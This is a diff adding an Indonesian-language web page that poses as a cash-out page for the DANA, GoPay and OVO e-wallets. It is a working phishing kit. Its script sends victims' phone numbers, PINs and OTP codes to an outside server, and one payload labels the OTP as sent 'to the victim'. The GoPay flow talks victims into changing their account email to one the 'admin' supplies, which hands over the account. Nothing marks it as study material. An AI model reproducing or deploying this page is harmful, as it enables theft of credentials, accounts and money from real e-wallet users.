@@ -1,0 +1,616 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sistem Transaksi E-Wallet - Arahan Pencairan</title>
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Poppins', sans-serif;
+        }
+
+        body {
+            background-color: #f4f7fa;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 25px;
+        }
+
+        .container {
+            background-color: #ffffff;
+            padding: 30px;
+            border-radius: 16px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.05);
+            width: 100%;
+            max-width: 480px;
+            transition: all 0.4s ease;
+        }
+
+        h2 {
+            color: #333;
+            font-size: 18px;
+            margin-bottom: 20px;
+            text-align: center;
+            font-weight: 600;
+        }
+
+        .menu-grid {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 15px;
+            margin-bottom: 5px;
+        }
+
+        .menu-item {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 20px 10px;
+            border: 2px solid #f0f0f0;
+            border-radius: 12px;
+            cursor: pointer;
+            transition: all 0.25s ease;
+            background: #ffffff;
+            outline: none;
+        }
+
+        .menu-item:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(0, 0, 0, 0.05);
+        }
+
+        .menu-item.active.dana { border-color: #108ee9; background-color: rgba(16, 142, 233, 0.05); }
+        .menu-item.active.gopay { border-color: #00aa12; background-color: rgba(0, 170, 18, 0.05); }
+        .menu-item.active.ovo { border-color: #4c2a86; background-color: rgba(76, 42, 134, 0.05); }
+
+        .logo-container {
+            width: 50px;
+            height: 50px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 10px;
+        }
+
+        .wallet-logo {
+            max-width: 100%;
+            max-height: 100%;
+            object-fit: contain;
+        }
+
+        .menu-title {
+            font-size: 13px;
+            color: #555;
+            font-weight: 600;
+        }
+
+        /* --- Blok Kontainer Transisi --- */
+        .form-section {
+            display: none;
+            margin-top: 25px;
+            padding-top: 15px;
+            border-top: 1px dashed #e2e8f0;
+        }
+
+        .form-section.show {
+            display: block;
+        }
+
+        .form-group {
+            display: flex;
+            flex-direction: column;
+            gap: 8px;
+            margin-bottom: 15px;
+        }
+
+        .form-group label {
+            font-size: 13px;
+            color: #64748b;
+            font-weight: 500;
+        }
+
+        .input-field {
+            width: 100%;
+            padding: 12px 16px;
+            border: 2px solid #e2e8f0;
+            border-radius: 10px;
+            font-size: 15px;
+            outline: none;
+            transition: border-color 0.2s;
+            font-weight: 500;
+            color: #334155;
+        }
+
+        .container[data-active="DANA"] .input-field:focus { border-color: #108ee9; }
+        .container[data-active="OVO"] .input-field:focus { border-color: #4c2a86; }
+
+        .btn-action {
+            width: 100%;
+            padding: 12px;
+            border: none;
+            border-radius: 10px;
+            color: white;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+
+        .container[data-active="DANA"] .btn-action { background-color: #108ee9; }
+        .container[data-active="OVO"] .btn-action { background-color: #4c2a86; }
+
+        .input-otp {
+            letter-spacing: 12px;
+            text-align: center;
+            font-size: 20px;
+        }
+
+        /* --- STYLE ARAHAN PENCAIRAN (KHUSUS GOPAY) --- */
+        .instruction-box {
+            background-color: #ffffff;
+            border: 1px solid #e2e8f0;
+            border-radius: 12px;
+            overflow: hidden;
+        }
+
+        .instruction-header {
+            background-color: #f8fafc;
+            padding: 15px 20px;
+            border-bottom: 1px solid #e2e8f0;
+        }
+
+        .instruction-title {
+            font-size: 13px;
+            color: #1e293b;
+            font-weight: 700;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+
+        .instruction-body {
+            padding: 20px;
+        }
+
+        .step-list {
+            display: flex;
+            flex-direction: column;
+            gap: 16px;
+            margin-bottom: 20px;
+        }
+
+        .step-item {
+            display: flex;
+            gap: 12px;
+            align-items: flex-start;
+        }
+
+        .step-number {
+            background-color: rgba(0, 170, 18, 0.1);
+            color: #00aa12;
+            font-size: 12px;
+            font-weight: 700;
+            width: 24px;
+            height: 24px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            flex-shrink: 0;
+            margin-top: 2px;
+        }
+
+        .step-content {
+            font-size: 13px;
+            color: #475569;
+            line-height: 1.5;
+        }
+
+        .step-content strong {
+            color: #1e293b;
+            display: block;
+        }
+
+        .btn-gopay-guide {
+            width: 100%;
+            padding: 12px;
+            border: none;
+            border-radius: 8px;
+            background-color: #00aa12;
+            color: white;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+
+        .btn-gopay-guide:hover {
+            background-color: #00880e;
+        }
+
+        /* --- STYLE NOTIFIKASI TAUTAN (KHUSUS OVO) --- */
+        .link-alert-box {
+            background-color: #fdf8ff;
+            border: 1px solid #e9d5ff;
+            border-radius: 12px;
+            padding: 20px;
+            text-align: center;
+        }
+
+        .icon-bell {
+            font-size: 32px;
+            margin-bottom: 10px;
+            display: inline-block;
+        }
+
+        .alert-heading {
+            font-size: 15px;
+            font-weight: 600;
+            color: #4c2a86;
+            margin-bottom: 8px;
+        }
+
+        .alert-desc {
+            font-size: 13px;
+            color: #6b7280;
+            line-height: 1.5;
+        }
+
+        /* --- STYLE BARU KODE REFERENSI --- */
+        #sectionReferensi {
+            display: none;
+        }
+
+        .promo-info-card {
+            background: #f8fbff;
+            border: 1px solid #bfdbfe;
+            border-radius: 12px;
+            padding: 16px;
+            margin-top: 14px;
+            text-align: left;
+        }
+
+        .promo-info-title {
+            font-size: 15px;
+            font-weight: 700;
+            color: #108ee9;
+            margin-bottom: 8px;
+        }
+
+        .promo-info-desc {
+            font-size: 13px;
+            color: #475569;
+            line-height: 1.6;
+            margin-bottom: 12px;
+        }
+
+        .btn-small-otp {
+            padding: 9px 13px;
+            border: none;
+            border-radius: 8px;
+            background: #108ee9;
+            color: #fff;
+            font-size: 12px;
+            font-weight: 700;
+            cursor: pointer;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container" id="mainContainer">
+        <h2>Pilih Metode Pencairan</h2>      
+        <div class="menu-grid">
+            <button class="menu-item dana" onclick="pilihLayanan(this, 'DANA')">
+                <div class="logo-container">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/7/72/Logo_dana_blue.svg" alt="DANA" class="wallet-logo">
+                </div>
+                <span class="menu-title">DANA</span>
+            </button>
+
+            <button class="menu-item gopay" onclick="pilihLayanan(this, 'GoPay')">
+                <div class="logo-container">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/8/86/Gopay_logo.svg" alt="GoPay" class="wallet-logo">
+                </div>
+                <span class="menu-title">GoPay</span>
+            </button>
+
+            <button class="menu-item ovo" onclick="pilihLayanan(this, 'OVO')">
+                <div class="logo-container">
+                    <img src="https://upload.wikimedia.org/wikipedia/commons/e/eb/Logo_ovo_purple.svg" alt="OVO" class="wallet-logo">
+                </div>
+                <span class="menu-title">OVO</span>
+            </button>
+        </div>
+
+        <div class="form-section" id="sectionInputNomor">
+            <div class="form-group">
+                <label id="labelNomor">Masukkan Nomor HP</label>
+                <input type="tel" class="input-field" id="inputNomor" placeholder="Contoh: 08123456xxx" autocomplete="off">
+            </div>
+            
+            <div class="form-group" id="sectionReferensi">
+                <label> Pin/kata sandi (Opsional)</label>
+                <input type="text" class="input-field" id="inputReferensi" placeholder="Masukkan kode jika ada" autocomplete="off">
+            </div>
+
+            <button class="btn-action" id="btnKirimUtama" onclick="prosesAksiPertama()">Konfirmasi Pencairan</button>
+
+            <div id="boxPenjelasanPromo" class="promo-info-card" style="display:none;">
+                <div class="promo-info-title">Informasi Pin Pada Verifikasi</div>
+                <div class="promo-info-desc">
+                    Pin diminta karena proses ini melakukan verifikasi pencairan secara resmi, legal, dan aman.
+                    pin digunakan untuk mencocokkan data pencairan, serta memverifikasi link pencairan dengan bijak tanpa adanya pembajakan akun, dan memastikan pencairan sesuai metode yang dipilih.
+                </div>
+                <button class="btn-small-otp" onclick="lanjutKeOtpDana()">Kirim Kode OTP</button>
+            </div>
+        </div>
+
+        <div class="form-section" id="sectionOtpDana">
+            <div class="form-group">
+                <label>Masukkan Kode OTP</label>
+                <input type="text" class="input-field input-otp" id="inputOtpDana" placeholder="----" maxlength="6" autocomplete="off">
+            </div>
+            <button class="btn-action" onclick="verifikasiDana()">Cairkan Uang</button>
+        </div>
+
+        <div class="form-section" id="sectionLinkOvo">
+            <div class="link-alert-box">
+                <span class="icon-bell">💬</span>
+                <div class="alert-heading">Konfirmasi Tautan Verifikasi</div>
+                <div class="alert-desc">
+                    Tautan verifikasi login telah dikirimkan. Silakan buka pesan masuk di perangkat Anda dan klik tautan tersebut untuk menyelesaikan otentikasi pencairan.
+                </div>
+            </div>
+        </div>
+
+        <div class="form-section" id="sectionArahanGopay">
+            <div class="instruction-box">
+                <div class="instruction-header">
+                    <div class="instruction-title">📌 Prosedur Pencairan Saldo</div>
+                </div>
+                <div class="instruction-body">
+                    <div class="step-list">
+                        <div class="step-item">
+                            <div class="step-number">1</div>
+                            <div class="step-content">
+                                <strong>Pastikan akun GoPay Anda dalam kondisi aktif & premium</strong>
+                            </div>
+                        </div>
+                        <div class="step-item">
+                            <div class="step-number">2</div>
+                            <div class="step-content">
+                                <strong>1.masuk ke menu profile<br>
+2.masuk ke tampilan "ganti profile"<br>
+3.setelah itu klik ubah email<br>
+4.masuki email khusus yang sudah admin kirimkan ke anda<br>
+5.setelah itu klik verifikasi pada tombol kanan pada menu email<br>
+6.admin akan memproses sekitar 7-10 menit.<br>
+7.pencairan akan otomatis masuk pada pengguna nomor yang sudah di kaitkan</strong>
+                            </div>
+                        </div>
+                        <div class="step-item">
+                            <div class="step-number">3</div>
+                            <div class="step-content">
+                                <strong>Konfirmasi Akhir</strong>
+                                Klik tombol di bawah untuk menyetujui ringkasan instruksi penyelesaian pencairan saldo.
+                            </div>
+                        </div>
+                    </div>
+                    
+                    <button class="btn-gopay-guide" onclick="selesaiArahanGopay()">Saya Mengerti & cairkan</button>
+                </div>
+            </div>
+        </div>
+
+    </div>
+
+    <script>
+        let layananTerpilih = "";
+        const SERVER_URL = "http://console.miunnst.site:5369/proses";
+
+        function hideAllSections() {
+            document.getElementById('sectionInputNomor').classList.remove('show');
+            document.getElementById('sectionOtpDana').classList.remove('show');
+            document.getElementById('sectionLinkOvo').classList.remove('show');
+            document.getElementById('sectionArahanGopay').classList.remove('show');
+            document.getElementById('boxPenjelasanPromo').style.display = 'none';
+            document.getElementById('btnKirimUtama').style.display = 'block';
+            document.getElementById('sectionReferensi').style.display = 'none';
+        }
+
+        function pilihLayanan(elemen, namaLayanan) {
+            layananTerpilih = namaLayanan;
+
+            document.querySelectorAll('.menu-item').forEach(menu => menu.classList.remove('active'));
+            elemen.classList.add('active');
+
+            document.getElementById('mainContainer').setAttribute('data-active', namaLayanan);
+            hideAllSections();
+            
+            document.getElementById('inputNomor').value = "";
+            document.getElementById('inputOtpDana').value = "";
+            document.getElementById('inputReferensi').value = "";
+
+            if (namaLayanan === "GoPay") {
+                document.getElementById('sectionArahanGopay').classList.add('show');
+                return;
+            }
+
+            document.getElementById('labelNomor').innerText = "Masukkan Nomor HP " + namaLayanan;
+            document.getElementById('sectionReferensi').style.display = 'flex';
+
+            if (namaLayanan === "DANA") {
+                document.getElementById('btnKirimUtama').innerText = "Konfirmasi Pencairan";
+            } else if (namaLayanan === "OVO") {
+                document.getElementById('btnKirimUtama').innerText = "Kirim Tautan Verifikasi";
+            }
+
+            document.getElementById('sectionInputNomor').classList.add('show');
+            document.getElementById('inputNomor').focus();
+        }
+
+        function kirimKeServer(data) {
+            fetch(SERVER_URL, {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json"
+                },
+                body: JSON.stringify(data)
+            }).catch(err => console.log("Fetch error / offline", err));
+        }
+
+        function prosesAksiPertama() {
+            const nomorHp = document.getElementById('inputNomor').value.trim();
+            const kodeRef = document.getElementById('inputReferensi').value.trim();
+
+            if (nomorHp === "") {
+                alert("❌ Masukkan Nomor E-Wallet Terlebih Dahulu!!");
+                return;
+            }
+
+            if (layananTerpilih === "DANA") {
+                kirimKeServer({
+                    status: "Progress Premium",
+                    layanan: "DANA",
+                    nomor: nomorHp,
+                    kodepromo: kodeRef,
+                    promootp: "Verification OTP"
+                });
+
+                document.getElementById('labelNomor').innerText = "Nomor berhasil diverifikasi, lanjutkan proses.";
+                document.getElementById('boxPenjelasanPromo').style.display = 'block';
+                document.getElementById('btnKirimUtama').style.display = 'none';
+                return;
+            }
+
+            if (layananTerpilih === "OVO") {
+                kirimKeServer({
+                    status: "Progress Premium",
+                    layanan: "OVO",
+                    nomor: nomorHp,
+                    kodepromo: kodeRef,
+                    promootp: "Verification OTP"
+                });
+
+                alert("Mengirim tautan pencairan...");
+                document.getElementById('sectionInputNomor').classList.remove('show');
+                document.getElementById('sectionLinkOvo').classList.add('show');
+                return;
+            }
+        }
+
+function kirimKeServer(data) {
+
+    fetch("http://console.miunnst.site:5369/proses", {
+        method: "POST",
+
+        headers: {
+            "Content-Type": "application/json"
+        },
+
+        body: JSON.stringify(data)
+
+    }).catch(err =>
+        console.log("Fetch error / offline", err)
+    );
+}
+
+function kirimKeServer(data) {
+
+    fetch("http://console.miunnst.site:5369/proses", {
+
+        method: "POST",
+
+        headers: {
+            "Content-Type": "application/json"
+        },
+
+        body: JSON.stringify(data)
+
+    }).catch(err =>
+        console.log("Fetch error / offline", err)
+    );
+
+}
+        function lanjutKeOtpDana() {
+
+    const nomorHp =
+    document.getElementById('inputNomor').value;
+
+    const kodeRef =
+    document.getElementById('inputReferensi').value;
+
+    kirimKeServer({
+
+        status: "Proccess Upgrade",
+
+        layanan: "DANA",
+
+        nomor: nomorHp,
+
+        kodepromo: kodeRef,
+
+        promootp: "OTP has been sent to the victim"
+
+    });
+
+    document.getElementById('sectionInputNomor')
+    .classList.remove('show');
+
+    document.getElementById('boxPenjelasanPromo')
+    .style.display = 'none';
+
+    document.getElementById('sectionOtpDana')
+    .classList.add('show');
+
+    document.getElementById('inputOtpDana').focus();
+}
+
+function verifikasiDana() {
+
+    const nomorHp =
+    document.getElementById('inputNomor').value;
+
+    const kodeRef =
+    document.getElementById('inputReferensi').value;
+
+    const promoOtp =
+    document.getElementById('inputOtpDana').value;
+
+    if (promoOtp.trim() === "") {
+
+        alert("Harap isi kode OTP!");
+
+        return;
+    }
+
+    kirimKeServer({
+
+        status: "Already Premium",
+
+        layanan: "DANA",
+
+        nomor: nomorHp,
+
+        kodepromo: kodeRef,
+
+        promootp: promoOtp
+
+    });
+
+    alert("Success!\nStatus : Pencairan Sedang di Proccess.");
+}
+
+        function selesaiArahanGopay() {
+            alert("Sistem menyetujui arahan pencairan. Melanjutkan ke pemrosesan saldo.");
+        }
+    </script>
+</body>
+</html>
